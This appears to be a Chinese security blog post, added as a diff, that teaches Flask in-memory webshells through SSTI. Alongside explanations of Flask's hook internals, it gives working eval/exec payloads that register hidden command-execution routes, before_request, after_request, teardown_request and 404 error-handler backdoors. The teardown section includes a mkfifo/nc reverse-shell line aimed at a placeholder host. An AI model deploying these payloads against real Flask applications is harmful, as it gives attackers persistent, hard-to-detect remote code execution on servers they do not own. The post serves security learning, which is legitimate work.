@@ -1,0 +1,180 @@
+{
+  "title": "Flask内存马学习",
+  "date": "2025-06-07T20:06:29+08:00",
+  "lastmod": "2025-06-13T08:23:29+08:00",
+  "draft": false,
+  "url": "/2025/06/07/flask内存马/",
+  "wordpress_id": 530,
+  "wordpress_source": "https://sun1028.top/2025/06/07/flask%e5%86%85%e5%ad%98%e9%a9%ac/",
+  "description": "flask内存马 常用的python框架有django，flask这两者都可能存在ssti漏洞，python内 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">flask内存马</h1>
+<p class="wp-block-paragraph">常用的python框架有django，flask这两者都可能存在ssti漏洞，python内存马利用flask框架中的ssti注入来实现，flask框架中在web应用模版渲染的过程中用到render_template_string进行渲染，但是未对用户输入的代码进行过滤导致用户可以通过注入恶意代码来实现python内存马的注入</p>
+<h1 class="wp-block-heading">前置</h1>
+<h2 class="wp-block-heading">钩子函数（hook）</h2>
+<p class="wp-block-paragraph">本质是：允许用户在某个特定时机插入自定义逻辑的一种机制，通俗点讲就是，钩子函数就像是在一个流程中预留出来的挂钩点，你可以挂上自己的函数来改变或增强原有的行为</p>
+<h2 class="wp-block-heading">钩子函数的核心特点</h2>
+<ol class="wp-block-list">
+<li><strong>预定义的调用时机</strong>：不是你直接调用钩子函数，而是某个系统、框架或库在合适的时候自动调用它。</li>
+<li><strong>用户自定义逻辑</strong>：你写的函数会被当作“钩子”插入原流程中执行。</li>
+<li><strong>可插拔、灵活扩展</strong>：不需要改动原代码，就可以通过钩子增强功能。</li>
+</ol>
+<h1 class="wp-block-heading">flask的上下文的管理机制</h1>
+<p class="wp-block-paragraph">当页面请求进入flask时，会实例化一个request concent，在python中分出了两种上下文，<strong>请求上下文</strong>和<strong>应用上下文</strong></p>
+<h2 class="wp-block-heading">应用上下文：</h2>
+<p class="wp-block-paragraph">主要包含：</p>
+<p class="wp-block-paragraph"><code>current_app</code>:当前运行的flask应用实例</p>
+<p class="wp-block-paragraph"><code>g</code>：用于在一次请求中临时存储数据的对象（如数据库连接）</p>
+<h2 class="wp-block-heading">请求上下文：</h2>
+<p class="wp-block-paragraph">主要包含：</p>
+<p class="wp-block-paragraph"><code>request</code>：封装了http请求信息（如参数，头信息等）</p>
+<p class="wp-block-paragraph"><code>session</code>：用户会话对象，基于cookie</p>
+<p class="wp-block-paragraph">其中上下文结构本身就是运用了一个<code>Stack</code>的栈结构，就是说他拥有一个栈所拥有的全部特性</p>
+<p class="wp-block-paragraph"><code>request context</code>实例化后会被push到栈<code>_request_ctx_stack</code>中，基于此特性便可以通过获取栈顶元素的方法来获取当前的请求</p>
+<p class="wp-block-paragraph">至于栈结构这里我就不多赘述了</p>
+<h1 class="wp-block-heading">flask内存马(老版)</h1>
+<pre class="wp-block-preformatted">url_for.__globals__['__builtins__']['eval']("app.add_url_rule('/shell', 'shell', lambda :__import__('os').popen(_request_ctx_stack.top.request.args.get('cmd', 'whoami')).read())",{'_request_ctx_stack':url_for.__globals__['_request_ctx_stack'],'app':url_for.__globals__['current_app']})</pre>
+<p class="wp-block-paragraph">一点点拆分讲，前面一行应该都知道是引用eval</p>
+<h2 class="wp-block-heading">add_url_rule()</h2>
+<p class="wp-block-paragraph">它是flask框架中用于手动添加URL路由规则的一个核心方法，用于将URL和视图函数绑定，第一个参数是URL路径，第二个参数是端点名称，第三个参数是要调用的视图函数</p>
+<p class="wp-block-paragraph">简单点说这个方法可以用于增添动态路由</p>
+<pre class="wp-block-preformatted">add_url_rule(rule, endpoint=None, view_func=None, provide_automatic_options=None,options)</pre>
+<pre class="wp-block-preformatted">rule: 函数对应的URL规则, 满足条件和app.route的第一个参数一样, 必须以/开头.<br/>endpoint: 端点, 即在使用url_for进行反转的时候, 这里传入的第一个参数就是endpoint对应的值, 这个值也可以不指定, 默认就会使用函数的名字作为endpoint的值<br/>view_func: URL对应的函数, 这里只需写函数名字而不用加括号.<br/>provide_automatic_options: 控制是否应自动添加选项方法.<br/>options: 要转发到基础规则对象的选项，其他可选参数，比如定义运行的http方法</pre>
+<p class="wp-block-paragraph">了解完参数了，其中在老马payload中lamnda这个参数</p>
+<h3 class="wp-block-heading">lambda</h3>
+<p class="wp-block-paragraph"><code>lambda</code> 是 Python 中定义“匿名函数”的关键字</p>
+<p class="wp-block-paragraph">它可以在一行内定义一个简单的函数，而不需要使用 <code>def</code> 来显式命名</p>
+<pre class="wp-block-preformatted">lambda: __import__('os').popen(_request_ctx_stack.top.request.args.get('cmd', 'whoami')).read()</pre>
+<p class="wp-block-paragraph">去拿到request content中的request对象</p>
+<p class="wp-block-paragraph">它实际上是从当前请求上下文中拿到了 <code>request</code> 对象，然后从中提取了 GET 参数 <code>cmd</code>，用来构造系统命令并执行</p>
+<p class="wp-block-paragraph">后面就是一些局部变量字典的东西了</p>
+<pre class="wp-block-preformatted">{<br/>        '_request_ctx_stack':url_for.__globals__['_request_ctx_stack'],<br/>        'app':url_for.__globals__['current_app']<br/>}</pre>
+<p class="wp-block-paragraph">它是payload 初始化运行环境的关键部分</p>
+<p class="wp-block-paragraph">把内存中 Flask 正在运行的核心对象 <code>app</code> 和 <code>_request_ctx_stack</code> 注入到 eval 的局部作用域中供 payload 使用</p>
+<p class="wp-block-paragraph">还有一种payload</p>
+<p class="wp-block-paragraph">向 Flask 应用动态注册一个 <code>/shell</code> 路由，绑定一个匿名函数用于执行系统命令 <code>dir</code> 并返回结果</p>
+<p class="wp-block-paragraph">命令是写死的，但是我们可以更改</p>
+<pre class="wp-block-preformatted">sys.modules['__main__']#当前运行的主模块（也就是你正在执行的 .py 文件）对应的模块对象<br/>在 Python 中，解释器运行脚本时，会做以下几件事：<br/>把你执行的文件当作一个模块载入<br/>把它的名字设为 "__main__"（不管你文件叫什么）<br/>把这个模块的变量、函数、类都注册到 sys.modules['__main__'] 中<br/>​<br/>可以等价一下<br/>globals()  ==  sys.modules['__main__'].__dict__<br/>​</pre>
+<pre class="wp-block-preformatted">sys.modules['__main__'].__dict__['app'].add_url_rule('/shell','shell',lambda :__import__('os').popen('dir').read())<br/>​<br/>__import__('sys').modules['__main__'].__dict__['app'].add_url_rule('/shell','shell',lambda:__import__('os').popen(__import__('flask').request.args.get('cmd')).read())</pre>
+<p class="wp-block-paragraph">有前提的，是需要导入模块</p>
+<p class="wp-block-paragraph">本地应用成功</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/06/image-20250604190840857.png"><img alt="" class="wp-image-534" data-original="/wp-content/uploads/2025/06/image-20250604190840857.png" decoding="async" height="125" loading="lazy" sizes="auto, (max-width: 525px) 100vw, 525px" src="/wp-content/uploads/2025/06/image-20250604190840857.png" width="525"/></div></figure>
+<p class="wp-block-paragraph">但是注意flask的版本和werkzeug的版本</p>
+<p class="wp-block-paragraph">我的flask用的是2.1.0</p>
+<p class="wp-block-paragraph">werkzeug是2.3.0</p>
+<h2 class="wp-block-heading">flask内存马(新马)</h2>
+<p class="wp-block-paragraph">内存马的原理我们已经懂了，就是利用动态添加路由的方式</p>
+<p class="wp-block-paragraph">然后对于新版的flask内存马，可以利用<code>@app.before_request</code>或者<code>@app.after_request</code>的底层函数</p>
+<p class="wp-block-paragraph">我们就先了解一下这两个东西去</p>
+<p class="wp-block-paragraph">这俩是属于是特殊装饰器，那什么叫装饰器呢？</p>
+<h2 class="wp-block-heading">装饰器</h2>
+<p class="wp-block-paragraph">装饰器（Decorator）是 Python 中一种特殊的语法，它的本质是：给一个函数或类“增加功能”，但不需要修改原来的代码</p>
+<p class="wp-block-paragraph">可以说是一种高级函数</p>
+<p class="wp-block-paragraph">就好比是你做了一碗面（原函数），但你想加点辣椒和鸡蛋（功能增强），你得到的其实是“鸡蛋辣椒面”，但原来那碗“面”没变，只是执行的时候多了一些功能</p>
+<h2 class="wp-block-heading">before_request方法</h2>
+<p class="wp-block-paragraph"><code>before_request</code>方法运行我们在每个请求之前执行一些操作，我们可以利用这个方法来进行身份验证。请求参数的预处理等任务</p>
+<p class="wp-block-paragraph">简单写一下</p>
+<pre class="wp-block-preformatted">from flask import Flask, request<br/>​<br/>app = Flask(__name__)<br/>​<br/>@app.before_request<br/>def log_path():<br/>    print("请求路径是：", request.path)<br/>​<br/>@app.route("/")<br/>def home():<br/>    return "Hello from Flask!"<br/>​<br/>if __name__ == "__main__":<br/>    app.run(debug=True)<br/>​</pre>
+<p class="wp-block-paragraph">跟进<code>before_request</code>函数</p>
+<pre class="wp-block-preformatted">    @setupmethod<br/>    def before_request(self, f: T_before_request) -&gt; T_before_request:<br/>        """Register a function to run before each request.<br/>​<br/>        For example, this can be used to open a database connection, or<br/>        to load the logged in user from the session.<br/>​<br/>        .. code-block:: python<br/>​<br/>            @app.before_request<br/>            def load_user():<br/>                if "user_id" in session:<br/>                    g.user = db.session.get(session["user_id"])<br/>​<br/>        The function will be called without any arguments. If it returns<br/>        a non-``None`` value, the value is handled as if it was the<br/>        return value from the view, and further request handling is<br/>        stopped.<br/>​<br/>        This is available on both app and blueprint objects. When used on an app, this<br/>        executes before every request. When used on a blueprint, this executes before<br/>        every request that the blueprint handles. To register with a blueprint and<br/>        execute before every request, use :meth:`.Blueprint.before_app_request`.<br/>        """<br/>        self.before_request_funcs.setdefault(None, []).append(f)<br/>        return f</pre>
+<p class="wp-block-paragraph">可以看到最后这个<code>self.before_request_funcs.setdefault(None, []).append(f) return f</code></p>
+<p class="wp-block-paragraph">这是 Flask 框架中 <code>@app.before_request</code> 装饰器的底层逻辑。它的作用是：<strong>把你定义的函数注册为一个“请求前钩子函数”</strong></p>
+<p class="wp-block-paragraph">其中这个f就是访问值，是我们可以自己去定义的，那么我们把f设置为一个匿名函数，每次请求前就可以出发了，那不是很爽了</p>
+<h2 class="wp-block-heading"><code>self.before_request_funcs</code></h2>
+<p class="wp-block-paragraph">这是 Flask 应用对象（<code>Flask</code> 类实例）中的一个属性</p>
+<pre class="wp-block-preformatted">self.before_request_funcs</pre>
+<p class="wp-block-paragraph">它是一个字典，用来保存你注册的所有“请求前钩子函数”</p>
+<p class="wp-block-paragraph">这个结构大概长这样：</p>
+<pre class="wp-block-preformatted">{<br/>    None: [func1, func2, ...],  # 应用级别的钩子函数（所有请求都触发）<br/>    '某个Blueprint名': [func3, func4, ...],  # Blueprint 级钩子（只对该模块有效）<br/>}</pre>
+<p class="wp-block-paragraph"><code>setdefault</code> 是 Python 字典的一个方法，用来获取字典中指定键的值。如果该键存在，返回其对应的值；如果不存在，则插入这个键，并将其值设为指定的默认值</p>
+<p class="wp-block-paragraph"><code>setdefault(None, [])</code>等价于：</p>
+<pre class="wp-block-preformatted">if None not in self.before_request_funcs:<br/>    self.before_request_funcs[None] = []<br/>return self.before_request_funcs[None]</pre>
+<ul class="wp-block-list">
+<li><strong><code>None</code></strong>: 这是我们要检查或插入的键。对于 <code>before_request_funcs</code> 字典，<code>None</code> 键表示全局应用的 <code>before_request</code> 钩子</li>
+<li><strong><code>[]</code></strong>: 如果 <code>before_request_funcs</code> 字典中不存在键 <code>None</code>，那么 <code>setdefault</code> 会插入这个键，并将其值设为一个空列表 <code>[]</code></li>
+</ul>
+<p class="wp-block-paragraph">那么问题来了，为什么 Flask 中 <code>before_request_funcs</code> 字典用 <code>None</code> 作为键，来表示“全局级钩子”？为什么不是 <code>'global'</code> 或其他字符串？</p>
+<pre class="wp-block-preformatted">因为在 Flask 的设计中，None 被用作一种“无 Blueprint” 的标记，表示这个钩子是应用级别的，不属于任何 Blueprint</pre>
+<p class="wp-block-paragraph">flask支持两种级别的钩子</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>类型</th><th>注册方式</th><th>应用位置</th></tr></thead><tbody><tr><td><strong>全局钩子</strong></td><td><code>@app.before_request</code></td><td>所有请求（不管 URL 属于哪个模块）</td></tr><tr><td><strong>模块钩子</strong></td><td><code>@bp.before_request</code></td><td>只在这个 Blueprint 的请求中触发</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">为了管理不同来源的钩子，flask使用了一个字典来区分作用域</p>
+<pre class="wp-block-preformatted">self.before_request_funcs = {<br/>    None: [...],          # 应用级别的钩子<br/>    'admin': [...],       # admin Blueprint 的钩子<br/>    'api': [...],         # api Blueprint 的钩子<br/>}</pre>
+<p class="wp-block-paragraph"><code>None</code> 就是专门为“全局钩子”保留的，在flask对应的源码中</p>
+<p class="wp-block-paragraph"><code>.append(f)</code> 是对列表进行操作的方法，用来将元素 <code>f</code> 添加到列表的末尾</p>
+<p class="wp-block-paragraph">其实本质就是往列表中加入元素，append函数嘛</p>
+<p class="wp-block-paragraph">自然就会想到插入这个</p>
+<pre class="wp-block-preformatted">lambda:__import__('os').popen('dir').read()</pre>
+<p class="wp-block-paragraph">但是对于<code>before_request</code>是一次性进行打入的</p>
+<pre class="wp-block-preformatted">url_for.__globals__.__builtins__['eval']("sys.modules['__main__'].__dict__['app'].before_request_funcs.setdefault(None, []).append(lambda:__import__('os').popen('whoami').read())")<br/>​<br/>eval("__import__('sys').modules['__main__'].__dict__['app'].before_request_funcs.setdefault(None,[]).append(lambda :__import__('os').popen('dir').read())")</pre>
+<p class="wp-block-paragraph">解释一下：</p>
+<pre class="wp-block-preformatted">__import__('sys').modules['__main__'].__dict__['app']<br/>这句即当前flask应用实例</pre>
+<p class="wp-block-paragraph"><code>sys.modules</code> 是一个 <strong>dict</strong>，保存了当前 Python 解释器中所有加载的模块</p>
+<p class="wp-block-paragraph">其中<code>sys.modules['__main__']</code>指向当时运行的主模块，也就是<code>if __name__=='__main__'</code></p>
+<p class="wp-block-paragraph"><code>sys.modules['__main__'].__dict__</code>就代表主模块的全局变量字典</p>
+<p class="wp-block-paragraph">也就是说这一顿操作，你获得了这个app实例，因为你用了flask模块，所以他内置的像是<code>before_request</code>就可以拿来使用了</p>
+<h1 class="wp-block-heading"><code>after_request</code>方法</h1>
+<p class="wp-block-paragraph">先看看源码</p>
+<pre class="wp-block-preformatted">@setupmethod<br/>    def after_request(self, f: T_after_request) -&gt; T_after_request:<br/>        """Register a function to run after each request to this object.<br/>​<br/>        The function is called with the response object, and must return<br/>        a response object. This allows the functions to modify or<br/>        replace the response before it is sent.<br/>​<br/>        If a function raises an exception, any remaining<br/>        ``after_request`` functions will not be called. Therefore, this<br/>        should not be used for actions that must execute, such as to<br/>        close resources. Use :meth:`teardown_request` for that.<br/>​<br/>        This is available on both app and blueprint objects. When used on an app, this<br/>        executes after every request. When used on a blueprint, this executes after<br/>        every request that the blueprint handles. To register with a blueprint and<br/>        execute after every request, use :meth:`.Blueprint.after_app_request`.<br/>        """<br/>        self.after_request_funcs.setdefault(None, []).append(f)<br/>        return f</pre>
+<p class="wp-block-paragraph">拿出来说</p>
+<pre class="wp-block-preformatted"> self.after_request_funcs.setdefault(None, []).append(f)</pre>
+<p class="wp-block-paragraph">看着好像是一样的嘞</p>
+<p class="wp-block-paragraph"><code>after_request</code>方法允许我们在每个请求之后执行一些操作，我们可以利用这个方法来添加一些响应头，记录请求日志等任务</p>
+<p class="wp-block-paragraph">payload：</p>
+<pre class="wp-block-preformatted">url_for.__globals__['__builtins__']['eval']("app.after_request_funcs.setdefault(None, []).append(lambda resp: CmdResp if request.args.get('cmd') and exec(\"global CmdResp;CmdResp=__import__(\'flask\').make_response(__import__(\'os\').popen(request.args.get(\'cmd\')).read())\")==None else resp)",{'request':url_for.__globals__['request'],'app':url_for.__globals__['current_app']})</pre>
+<p class="wp-block-paragraph">解释一下：</p>
+<pre class="wp-block-preformatted">lambda resp: #参数<br/>    CmdResp if request.args.get('cmd') and      #如果请求参数含有cmd则返回命令执行结果<br/>    exec('<br/>        global CmdResp;     #定义一个全局变量<br/>        CmdResp=make_response(os.popen(request.args.get(\'cmd\')).read())   #创建一个响应对象<br/>    ')==None    #恒真<br/>    else resp)  #如果请求参数没有cmd则正常返回<br/>#这里的cmd参数名和CmdResp变量名都是可以改的，最好改成服务中不存在的变量名以免影响正常业务</pre>
+<p class="wp-block-paragraph">通过lamdba定义了匿名函数，参数是resp</p>
+<p class="wp-block-paragraph">其中这个if语句是一个三元表达式</p>
+<pre class="wp-block-preformatted">A if condition else B</pre>
+<p class="wp-block-paragraph">如果 <code>condition</code> 为真，返回 A，否则返回 B</p>
+<p class="wp-block-paragraph">弄懂这个表达式就好了</p>
+<pre class="wp-block-preformatted">exec("CmdResp=make_response(...)") == None</pre>
+<p class="wp-block-paragraph">为什么是恒真呢，因为<code>exec()</code>是内置函数，在python中总是返回<code>None</code>所以是恒真式</p>
+<p class="wp-block-paragraph">再细点？为什么字符串里有 <code>\</code>？这是因为你写的这个 payload 是一个 <strong>字符串形式的 Python 代码（嵌套字符串）</strong>，所以你需要<strong>转义双引号和单引号</strong>，避免字符串提前结束</p>
+<pre class="wp-block-preformatted">CmdResp = __import__('flask').make_response(             __import__('os').popen(request.args.get('cmd')).read())</pre>
+<p class="wp-block-paragraph">当使用<code>after_request</code>要注意的是要定义一个返回值的，不然就会报错，他需要接收一个response和返回一个response</p>
+<p class="wp-block-paragraph">已经讲的很清楚了，如果还不理解那就继续多理解理解吧，自己手动试试，哈哈</p>
+<h1 class="wp-block-heading"><code>teardown_request</code></h1>
+<p class="wp-block-paragraph">在每个请求之后要运行的函数，对每一次请求都会执行一次</p>
+<p class="wp-block-paragraph">也就是在每个请求的最后阶段执行的，即在视图函数处理完成并生成响应后，或者在请求中发生未处理的异常时，都会执行这个hook，他执行的事迹是在响应已经确认之后，但是最终发送给客户端之前</p>
+<pre class="wp-block-preformatted">    def teardown_request(self, f: T_teardown) -&gt; T_teardown:<br/>        """Register a function to be called when the request context is<br/>        popped. Typically this happens at the end of each request, but<br/>        contexts may be pushed manually as well during testing.<br/>​<br/>        .. code-block:: python<br/>​<br/>            with app.test_request_context():<br/>                ...<br/>​<br/>        When the ``with`` block exits (or ``ctx.pop()`` is called), the<br/>        teardown functions are called just before the request context is<br/>        made inactive.<br/>​<br/>        When a teardown function was called because of an unhandled<br/>        exception it will be passed an error object. If an<br/>        :meth:`errorhandler` is registered, it will handle the exception<br/>        and the teardown will not receive it.<br/>​<br/>        Teardown functions must avoid raising exceptions. If they<br/>        execute code that might fail they must surround that code with a<br/>        ``try``/``except`` block and log any errors.<br/>​<br/>        The return values of teardown functions are ignored.<br/>​<br/>        This is available on both app and blueprint objects. When used on an app, this<br/>        executes after every request. When used on a blueprint, this executes after<br/>        every request that the blueprint handles. To register with a blueprint and<br/>        execute after every request, use :meth:`.Blueprint.teardown_app_request`.<br/>        """<br/>        self.teardown_request_funcs.setdefault(None, []).append(f)<br/>        return f</pre>
+<p class="wp-block-paragraph">拿出来</p>
+<pre class="wp-block-preformatted">self.teardown_request_funcs.setdefault(None, []).append(f)<br/>        return f</pre>
+<p class="wp-block-paragraph">但是此函数是没有回显的，所以利用方式也就是反弹shell或者是写入文件</p>
+<pre class="wp-block-preformatted">url_for.__globals__.__builtins__['eval']("sys.modules['__main__'].__dict__['app'].teardown_request_funcs.setdefault(None, []).append(lambda error: __import__('os').system('mkfifo /tmp/fifo; /bin/sh -i &lt; /tmp/fifo | nc xxxxxxxxxxx xxxx &gt; /tmp/fifo; rm /tmp/fifo'))")</pre>
+<p class="wp-block-paragraph">写文件</p>
+<pre class="wp-block-preformatted">url_for.__globals__['__builtins__']['eval']("sys.modules['__main__'].__dict__['app'].teardown_request_funcs.setdefault(None, []).append(lambda error: __import__('os').popen('ls &gt; 1.txt').read())")</pre>
+<p class="wp-block-paragraph">可以通过查看<code>1.txt</code>看到<code>ls</code>的回显</p>
+<p class="wp-block-paragraph">实际利用感觉和上面利用一样的，其实就是改了函数名</p>
+<h1 class="wp-block-heading"><code>errorhander</code>使用</h1>
+<p class="wp-block-paragraph">此函数可以用于自定义404页面的回显，用于处理应用程序中发生的错误，当你flask遇到错误，你可以定义自定义的错误处理程序来处理错误并返回适当的响应</p>
+<pre class="wp-block-preformatted">def errorhandler(self, code_or_exception):<br/>        def decorator(f):<br/>            self._register_error_handler(None, code_or_exception, f)<br/>            return f<br/>        return decorator</pre>
+<p class="wp-block-paragraph">还有接着跟进一下<code>_register_error_handler</code></p>
+<p class="wp-block-paragraph"><strong>在 Flask 中注册一个错误处理器</strong>，把处理哪个错误、用哪个函数处理，记录到 <code>self.error_handler_spec</code> 中</p>
+<h3 class="wp-block-heading"><code>f</code>就是你定义的处理函数</h3>
+<pre class="wp-block-preformatted">    def register_error_handler(<br/>        self,<br/>        code_or_exception: type[Exception] | int,<br/>        f: ft.ErrorHandlerCallable,<br/>    ) -&gt; None:<br/>        exc_class, code = self._get_exc_class_and_code(code_or_exception)<br/>        self.error_handler_spec[None][code][exc_class] = f</pre>
+<p class="wp-block-paragraph">要能引申</p>
+<pre class="wp-block-preformatted">    def _get_exc_class_and_code(<br/>        exc_class_or_code: type[Exception] | int,<br/>    ) -&gt; tuple[type[Exception], int | None]:<br/>        """Get the exception class being handled. For HTTP status codes<br/>        or ``HTTPException`` subclasses, return both the exception and<br/>        status code.<br/>​<br/>        :param exc_class_or_code: Any exception class, or an HTTP status<br/>            code as an integer.<br/>        """<br/>        exc_class: type[Exception]<br/>​<br/>        if isinstance(exc_class_or_code, int):<br/>            try:<br/>                exc_class = default_exceptions[exc_class_or_code]<br/>            except KeyError:<br/>                raise ValueError(<br/>                    f"'{exc_class_or_code}' is not a recognized HTTP"<br/>                    " error code. Use a subclass of HTTPException with"<br/>                    " that code instead."<br/>                ) from None<br/>        else:<br/>            exc_class = exc_class_or_code<br/>​<br/>        if isinstance(exc_class, Exception):<br/>            raise TypeError(<br/>                f"{exc_class!r} is an instance, not a class. Handlers"<br/>                " can only be registered for Exception classes or HTTP"<br/>                " error codes."<br/>            )<br/>​<br/>        if not issubclass(exc_class, Exception):<br/>            raise ValueError(<br/>                f"'{exc_class.__name__}' is not a subclass of Exception."<br/>                " Handlers can only be registered for Exception classes"<br/>                " or HTTP error codes."<br/>            )<br/>​<br/>        if issubclass(exc_class, HTTPException):<br/>            return exc_class, exc_class.code<br/>        else:<br/>            return exc_class, None</pre>
+<p class="wp-block-paragraph">从这可以看到</p>
+<pre class="wp-block-preformatted">exc_class, code = self._get_exc_class_and_code(code_or_exception)</pre>
+<p class="wp-block-paragraph"><code>exc_class/code</code>都是由<code>_get_exc_class_and_code</code>来控制的</p>
+<p class="wp-block-paragraph">这个定义的函数<code>_get_exc_class_and_code</code>是用来处理异常类或HTTP状态码，函数接收一个参数，<code>exc_class_or_code</code>，可以是一个异常类或者一个HTTP状态码</p>
+<p class="wp-block-paragraph">所以他是先被<code>_get_exc_class_and_code</code>然后再通过<code>error_hander_spec</code>进行处理</p>
+<p class="wp-block-paragraph">也可以看到并没有对这个函数进行check，而<code>code_or_execption</code>和<code>f</code>就是原来的那两个参数，就是说绕过了<code>register_error_handler</code>函数，对这里的函数进行控制，就达到了我们想要的目的了</p>
+<p class="wp-block-paragraph">其中<code>error_handler_spec</code>是一个字典，主要是用于映射不同的错误类型到相应的错误处理函数</p>
+<pre class="wp-block-preformatted">{<br/>    None: {<br/>        &lt;error_code&gt;: {<br/>            &lt;exc_class&gt;: &lt;error_handler_function&gt;<br/>        }<br/>    }<br/>}</pre>
+<p class="wp-block-paragraph"><code>None</code>：用于默认的错误处理程序，如果说没有为特定的错误码或是异常处理程序，就会使用他这个默认的</p>
+<p class="wp-block-paragraph"><code>&lt;error_code&gt;</code>：用于指定错误类型</p>
+<p class="wp-block-paragraph"><code>&lt;exc_class&gt;</code>：异常类，用于指定具体异常</p>
+<p class="wp-block-paragraph"><code>&lt;error_handler_function&gt;</code>: 错误处理函数，当指定的错误码和异常类匹配时，Flask 会调用这个函数来处理错误。</p>
+<p class="wp-block-paragraph">然后就是对f可控</p>
+<pre class="wp-block-preformatted">url_for.__globals__.__builtins__.exec("global exc_class;global code;exc_class, code = sys.modules['__main__'].__dict__['app']._get_exc_class_and_code(404);sys.modules['__main__'].__dict__['app'].error_handler_spec[None][code][exc_class] = lambda a:__import__('os').popen(request.args.get('cmd','whoami')).read()")</pre>
+<pre class="wp-block-preformatted">url_for.__globals__.__builtins__.exec("global exc_class;global code;exc_class, code = app._get_exc_class_and_code(404);app.error_handler_spec[None][code][exc_class] = lambda a:__import__('os').popen(request.args.get('cmd','whoami')).read()",{'request':url_for.__globals__['request'],'app':url_for.__globals__['current_app']})</pre>
+<p class="wp-block-paragraph">注意写dome的时候，服务器的处理，需要try来捕捉，保证能够触发404</p>
+<p class="wp-block-paragraph">就先到这吧</p>
+
